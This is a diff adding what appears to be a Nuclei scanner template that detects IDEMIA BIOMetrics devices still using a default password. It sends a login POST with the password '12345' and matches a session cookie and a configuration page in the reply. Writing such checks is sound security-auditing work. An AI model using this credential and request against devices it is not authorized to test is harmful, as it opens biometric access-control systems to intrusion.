@@ -1,0 +1,45 @@
+id: idemia-biometrics-default-login
+name: IDEMIA BIOMetrics - Default Login
+author: Techryptic (@Tech)
+severity: medium
+description: IDEMIA BIOMetrics application  default login credentials were discovered.
+tags:
+- idemia
+- biometrics
+- default-login
+- vuln
+- nuclei
+references:
+- https://www.google.com/search?q=idemia+password%3D+%2212345%22
+info:
+  cwe-id: CWE-522
+  cvss-score: 5.8
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /cgi-bin/login.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+
+    password={{password}}'
+  attack: batteringram
+  payloads:
+    password:
+    - '12345'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - document.cookie ="session_id
+    - MA5G_general_configurations.htm
+  - type: word
+    negative: true
+    words:
+    - Invalid Password
+  - type: status
+    status:
+    - 200
